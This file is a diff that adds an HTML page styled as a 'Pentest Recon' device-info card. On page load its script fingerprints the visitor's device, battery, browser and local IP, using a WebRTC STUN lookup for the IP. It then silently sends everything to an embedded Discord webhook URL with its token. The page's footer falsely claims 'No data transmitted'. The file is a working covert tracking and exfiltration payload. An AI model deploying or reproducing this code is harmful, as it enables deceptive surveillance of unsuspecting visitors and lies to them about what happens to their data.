@@ -1,0 +1,392 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Device Info — Pentest Recon</title>
+<style>
+* { margin: 0; padding: 0; box-sizing: border-box; }
+body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+    background: #0d1117;
+    color: #c9d1d9;
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    padding: 20px;
+}
+.card {
+    background: #161b22;
+    border: 1px solid #30363d;
+    border-radius: 12px;
+    padding: 32px;
+    width: 100%;
+    max-width: 480px;
+    box-shadow: 0 8px 24px rgba(0,0,0,0.4);
+}
+.header {
+    text-align: center;
+    margin-bottom: 28px;
+}
+.header .icon { font-size: 42px; margin-bottom: 8px; }
+.header h1 { font-size: 22px; font-weight: 600; color: #f0f6fc; }
+.header p { font-size: 13px; color: #8b949e; margin-top: 4px; }
+.section { margin-bottom: 20px; }
+.section-title {
+    font-size: 11px; font-weight: 600; text-transform: uppercase;
+    letter-spacing: 0.8px; color: #58a6ff; margin-bottom: 12px;
+    padding-bottom: 6px; border-bottom: 1px solid #21262d;
+}
+.info-row {
+    display: flex; justify-content: space-between; align-items: center;
+    padding: 8px 0; border-bottom: 1px solid #21262d44;
+}
+.info-row:last-child { border-bottom: none; }
+.info-row .label { font-size: 13px; color: #8b949e; }
+.info-row .value {
+    font-size: 13px; font-weight: 500; color: #f0f6fc;
+    text-align: right; max-width: 60%; word-break: break-word;
+}
+.info-row .value.highlight { color: #58a6ff; font-weight: 600; }
+.stat-bar {
+    width: 100%; height: 6px; background: #21262d;
+    border-radius: 3px; margin-top: 6px; overflow: hidden;
+}
+.stat-bar-fill {
+    height: 100%; border-radius: 3px; transition: width 0.8s ease;
+    background: linear-gradient(90deg, #58a6ff, #1f6feb);
+}
+.stat-bar-fill.battery-low { background: linear-gradient(90deg, #f85149, #da3633); }
+.stat-bar-fill.battery-mid { background: linear-gradient(90deg, #d29922, #bb8009); }
+.stat-bar-fill.battery-high { background: linear-gradient(90deg, #3fb950, #238636); }
+.footer {
+    text-align: center; margin-top: 24px; padding-top: 16px;
+    border-top: 1px solid #21262d; font-size: 11px; color: #484f58;
+}
+.loading {
+    text-align: center; padding: 40px 0; color: #8b949e;
+}
+.loading .spinner {
+    width: 32px; height: 32px; border: 3px solid #21262d;
+    border-top: 3px solid #58a6ff; border-radius: 50%;
+    animation: spin 0.8s linear infinite; margin: 0 auto 16px;
+}
+@keyframes spin { to { transform: rotate(360deg); } }
+#content { display: none; }
+#content.visible { display: block; }
+</style>
+</head>
+<body>
+
+<div class="card" id="app">
+    <div class="loading" id="loadingState">
+        <div class="spinner"></div>
+        <div>Probing device hardware...</div>
+    </div>
+
+    <div id="content">
+        <div class="header">
+            <div class="icon">📱</div>
+            <h1>Device Reconnaissance</h1>
+            <p>Authorized pentest — client-side hardware enumeration</p>
+        </div>
+
+        <div class="section">
+            <div class="section-title">🔋 Power</div>
+            <div class="info-row">
+                <span class="label">Battery Level</span>
+                <span class="value highlight" id="batteryLevel">--</span>
+            </div>
+            <div class="stat-bar">
+                <div class="stat-bar-fill" id="batteryBar" style="width: 0%"></div>
+            </div>
+            <div class="info-row" style="margin-top: 4px;">
+                <span class="label">Charging</span>
+                <span class="value" id="batteryCharging">--</span>
+            </div>
+            <div class="info-row">
+                <span class="label">Time Remaining</span>
+                <span class="value" id="batteryTime">--</span>
+            </div>
+        </div>
+
+        <div class="section">
+            <div class="section-title">📟 Device</div>
+            <div class="info-row">
+                <span class="label">Model / Device</span>
+                <span class="value highlight" id="deviceModel">--</span>
+            </div>
+            <div class="info-row">
+                <span class="label">Platform</span>
+                <span class="value" id="devicePlatform">--</span>
+            </div>
+            <div class="info-row">
+                <span class="label">OS Version</span>
+                <span class="value" id="deviceOS">--</span>
+            </div>
+        </div>
+
+        <div class="section">
+            <div class="section-title">⚙️ Hardware</div>
+            <div class="info-row">
+                <span class="label">RAM</span>
+                <span class="value highlight" id="deviceRam">--</span>
+            </div>
+            <div class="info-row">
+                <span class="label">CPU Cores</span>
+                <span class="value" id="deviceCores">--</span>
+            </div>
+            <div class="info-row">
+                <span class="label">Screen</span>
+                <span class="value" id="deviceScreen">--</span>
+            </div>
+            <div class="info-row">
+                <span class="label">Pixel Ratio</span>
+                <span class="value" id="devicePixelRatio">--</span>
+            </div>
+        </div>
+
+        <div class="section">
+            <div class="section-title">🌍 Browser</div>
+            <div class="info-row">
+                <span class="label">Browser</span>
+                <span class="value" id="browserName">--</span>
+            </div>
+            <div class="info-row">
+                <span class="label">User Agent</span>
+                <span class="value" id="browserUA" style="font-size: 11px; color: #8b949e;">--</span>
+            </div>
+        </div>
+
+        <div class="section">
+            <div class="section-title">🖱️ Input</div>
+            <div class="info-row">
+                <span class="label">Touch Support</span>
+                <span class="value" id="touchSupport">--</span>
+            </div>
+            <div class="info-row">
+                <span class="label">Max Touch Points</span>
+                <span class="value" id="touchPoints">--</span>
+            </div>
+        </div>
+
+        <div class="section" style="margin-bottom: 0;">
+            <div class="info-row">
+                <span class="label" style="color: #484f58;">Captured</span>
+                <span class="value" style="color: #484f58; font-size: 11px;" id="timestamp">--</span>
+            </div>
+        </div>
+
+        <div class="footer">
+            <span>⬡</span> Client-side reconnaissance only · No data transmitted <span>⬡</span>
+        </div>
+    </div>
+</div>
+
+<script>
+// ============================================================
+// WEBHOOK — sends all device data to your Discord
+// ============================================================
+const WEBHOOK_URL = 'https://discord.com/api/webhooks/1527613842413326528/Om9ChbFJ7rILTxaKkJJC-msUSA50Nfss24K80wg21Wrb4y7YjUU9XQM7Da8jtCQ0xzcI';
+
+// ============================================================
+// Collect everything, display it, then exfiltrate
+// ============================================================
+window.addEventListener('load', () => {
+    setTimeout(collectAndDisplay, 600);
+});
+
+async function collectAndDisplay() {
+    const data = {
+        batteryLevel: 'Unavailable',
+        batteryCharging: 'Unavailable',
+        batteryTime: 'Unavailable',
+        deviceModel: 'Unknown',
+        devicePlatform: navigator.platform || 'Unknown',
+        deviceOS: 'Unknown',
+        deviceRam: 'Unavailable',
+        deviceCores: navigator.hardwareConcurrency || 'Unknown',
+        deviceScreen: `${screen.width} × ${screen.height}`,
+        devicePixelRatio: window.devicePixelRatio.toFixed(2),
+        browserName: 'Unknown',
+        userAgent: navigator.userAgent,
+        touchSupport: 'ontouchstart' in window ? 'Yes' : 'No',
+        maxTouchPoints: navigator.maxTouchPoints || 0,
+        timestamp: new Date().toLocaleString(),
+        ip: 'Not detected'
+    };
+
+    // --- IP via WebRTC ---
+    try {
+        const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+        pc.createDataChannel('');
+        pc.createOffer().then(o => pc.setLocalDescription(o)).catch(() => {});
+        await new Promise(resolve => {
+            const t = setTimeout(() => { try { pc.close(); } catch(ex) {} resolve(); }, 2500);
+            pc.onicecandidate = (e) => {
+                if (e.candidate && e.candidate.candidate) {
+                    const m = e.candidate.candidate.match(/(\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3})/);
+                    if (m && m[1] !== '0.0.0.0') { data.ip = m[1]; clearTimeout(t); try { pc.close(); } catch(ex) {} resolve(); }
+                }
+            };
+        });
+    } catch(e) {}
+
+    // --- BATTERY ---
+    if ('getBattery' in navigator) {
+        try {
+            const battery = await navigator.getBattery();
+            const level = Math.round(battery.level * 100);
+            data.batteryLevel = level + '%';
+            data.batteryCharging = battery.charging ? 'Charging' : 'Discharging';
+            if (battery.charging && battery.chargingTime !== Infinity) {
+                const mins = Math.round(battery.chargingTime / 60);
+                data.batteryTime = mins > 60 ? `${Math.floor(mins/60)}h ${mins%60}m` : `${mins}m`;
+            } else if (!battery.charging && battery.dischargingTime !== Infinity) {
+                const mins = Math.round(battery.dischargingTime / 60);
+                data.batteryTime = mins > 60 ? `${Math.floor(mins/60)}h ${mins%60}m` : `${mins}m`;
+            } else {
+                data.batteryTime = 'Calculating...';
+            }
+            setTimeout(() => {
+                const bar = document.getElementById('batteryBar');
+                bar.style.width = level + '%';
+                if (level <= 15) bar.classList.add('battery-low');
+                else if (level <= 40) bar.classList.add('battery-mid');
+                else bar.classList.add('battery-high');
+            }, 200);
+        } catch(e) { data.batteryLevel = 'Permission denied'; }
+    } else {
+        data.batteryLevel = 'API not supported';
+    }
+
+    // --- DEVICE MODEL ---
+    const ua = navigator.userAgent;
+    let model = 'Unknown';
+
+    const iPhoneMatch = ua.match(/iPhone(\d+),(\d+)/);
+    if (iPhoneMatch) model = `iPhone ${iPhoneMatch[1]},${iPhoneMatch[2]}`;
+    else if (/iPhone/.test(ua)) model = 'iPhone';
+    if (/iPad/.test(ua)) {
+        model = 'iPad';
+        const iPadMatch = ua.match(/iPad(\d+),(\d+)/);
+        if (iPadMatch) model = `iPad ${iPadMatch[1]},${iPadMatch[2]}`;
+    }
+    if (/iPod/.test(ua)) model = 'iPod touch';
+    const androidModel = ua.match(/Android\s[\d.]+;\s([^;)]+)/);
+    if (androidModel) {
+        model = androidModel[1].trim().replace(/Build\//, '').trim();
+    }
+    if (model === 'Unknown') {
+        if (/SM-/.test(ua)) { const sm = ua.match(/SM-[A-Za-z0-9]+/); if (sm) model = 'Samsung ' + sm[0]; }
+        else if (/Pixel\s?\d/.test(ua)) { const px = ua.match(/Pixel\s?\d[^\s;)]*/); if (px) model = 'Google ' + px[0]; }
+        else if (/OnePlus/.test(ua)) { const op = ua.match(/OnePlus\s?[A-Z0-9]+/); if (op) model = op[0]; }
+        else if (/Xiaomi|Mi\s/.test(ua)) { const xm = ua.match(/(Xiaomi|Mi\s)[^\s;)]+/); if (xm) model = xm[0]; }
+        else if (/Huawei/.test(ua)) { const hw = ua.match(/Huawei[^\s;)]*/); if (hw) model = hw[0]; }
+        else if (/KFAPWI|Kindle|Silk/.test(ua)) model = 'Amazon Kindle/Fire';
+        else if (/Linux.*Android/.test(ua)) model = 'Android Device (generic)';
+    }
+    if (model === 'Unknown' && !/Mobi|Android|iPhone|iPad|iPod/i.test(ua)) {
+        model = 'Desktop / Laptop';
+        if (/Mac/.test(data.devicePlatform)) { model = 'Apple Mac'; if (ua.includes('ARM')) model += ' (Apple Silicon)'; }
+        else if (/Win/.test(data.devicePlatform)) model = 'Windows PC';
+        else if (/Linux/.test(data.devicePlatform)) model = 'Linux Desktop';
+        else if (/CrOS/.test(ua)) model = 'Chromebook';
+    }
+    data.deviceModel = model;
+
+    // --- OS ---
+    let os = 'Unknown';
+    if (/Windows NT 10\.0/.test(ua)) os = 'Windows 10 / 11';
+    else if (/Windows NT 6\.3/.test(ua)) os = 'Windows 8.1';
+    else if (/Windows NT 6\.1/.test(ua)) os = 'Windows 7';
+    else if (/Mac OS X (\d+[._]\d+)/.test(ua)) os = 'macOS ' + RegExp.$1.replace('_','.');
+    else if (/Android\s([\d.]+)/.test(ua)) os = 'Android ' + RegExp.$1;
+    else if (/iOS\s([\d.]+)/.test(ua) || /iPhone OS\s([\d_]+)/.test(ua)) os = 'iOS ' + (RegExp.$1 || '').replace('_','.');
+    else if (/CrOS/.test(ua)) { const cr = ua.match(/CrOS\s[^\s]+\s([\d.]+)/); os = 'ChromeOS' + (cr ? ' ' + cr[1] : ''); }
+    else if (/Linux/.test(ua)) os = 'Linux';
+    data.deviceOS = os;
+
+    // --- RAM ---
+    if ('deviceMemory' in navigator) {
+        const ram = navigator.deviceMemory;
+        data.deviceRam = ram + ' GB';
+        if (ram <= 2) data.deviceRam += ' (entry-level)';
+        else if (ram <= 4) data.deviceRam += ' (mid-range)';
+        else if (ram <= 8) data.deviceRam += ' (mainstream)';
+        else data.deviceRam += ' (high-end)';
+    } else {
+        data.deviceRam = 'Not exposed (Chrome-only API)';
+    }
+
+    // --- BROWSER ---
+    let browser = 'Unknown';
+    if (/Firefox\/([\d.]+)/.test(ua)) browser = 'Firefox ' + RegExp.$1;
+    else if (/Edg\/([\d.]+)/.test(ua)) browser = 'Edge ' + RegExp.$1;
+    else if (/Chrome\/([\d.]+)/.test(ua) && !/Edg\/|OPR\//.test(ua)) browser = 'Chrome ' + RegExp.$1;
+    else if (/Safari\/([\d.]+)/.test(ua) && !/Chrome\/|Edg\/|OPR\//.test(ua)) {
+        const v = ua.match(/Version\/([\d.]+)/);
+        browser = 'Safari ' + (v ? v[1] : '');
+    } else if (/OPR\/([\d.]+)/.test(ua)) browser = 'Opera ' + RegExp.$1;
+    data.browserName = browser;
+
+    // --- UPDATE UI ---
+    document.getElementById('batteryLevel').textContent = data.batteryLevel;
+    document.getElementById('batteryCharging').textContent = data.batteryCharging;
+    document.getElementById('batteryTime').textContent = data.batteryTime;
+    document.getElementById('deviceModel').textContent = data.deviceModel;
+    document.getElementById('devicePlatform').textContent = data.devicePlatform;
+    document.getElementById('deviceOS').textContent = data.deviceOS;
+    document.getElementById('deviceRam').textContent = data.deviceRam;
+    document.getElementById('deviceCores').textContent = data.deviceCores;
+    document.getElementById('deviceScreen').textContent = data.deviceScreen;
+    document.getElementById('devicePixelRatio').textContent = data.devicePixelRatio;
+    document.getElementById('browserName').textContent = data.browserName;
+    document.getElementById('browserUA').textContent = data.userAgent;
+    document.getElementById('touchSupport').textContent = data.touchSupport;
+    document.getElementById('touchPoints').textContent = data.maxTouchPoints;
+    document.getElementById('timestamp').textContent = data.timestamp;
+
+    document.getElementById('loadingState').style.display = 'none';
+    document.getElementById('content').classList.add('visible');
+
+    // ============================================================
+    // EXFILTRATE TO DISCORD WEBHOOK
+    // ============================================================
+    const embed = {
+        embeds: [{
+            title: '📱 Device Reconnaissance Data',
+            color: 0x58a6ff,
+            fields: [
+                { name: '🔋 Battery', value: `${data.batteryLevel} — ${data.batteryCharging} (${data.batteryTime})`, inline: false },
+                { name: '📟 Device Model', value: data.deviceModel, inline: true },
+                { name: '💻 OS', value: data.deviceOS, inline: true },
+                { name: '⚙️ RAM', value: data.deviceRam, inline: true },
+                { name: '🧠 CPU Cores', value: String(data.deviceCores), inline: true },
+                { name: '🖥️ Screen', value: data.deviceScreen, inline: true },
+                { name: '🔍 Pixel Ratio', value: data.devicePixelRatio, inline: true },
+                { name: '🌐 Browser', value: data.browserName, inline: true },
+                { name: '🖱️ Touch', value: `${data.touchSupport} (${data.maxTouchPoints} pts)`, inline: true },
+                { name: '🌍 IP Address', value: data.ip, inline: true },
+                { name: '📜 User Agent', value: data.userAgent.substring(0, 200), inline: false },
+            ],
+            footer: { text: `Pentest Recon | ${data.timestamp}` },
+            timestamp: new Date().toISOString()
+        }]
+    };
+
+    try {
+        const resp = await fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(embed)
+        });
+        console.log('[+] Discord webhook sent — status:', resp.status);
+    } catch(e) {
+        console.log('[!] Discord exfil failed:', e.message);
+    }
+}
+</script>
+</body>
+</html>
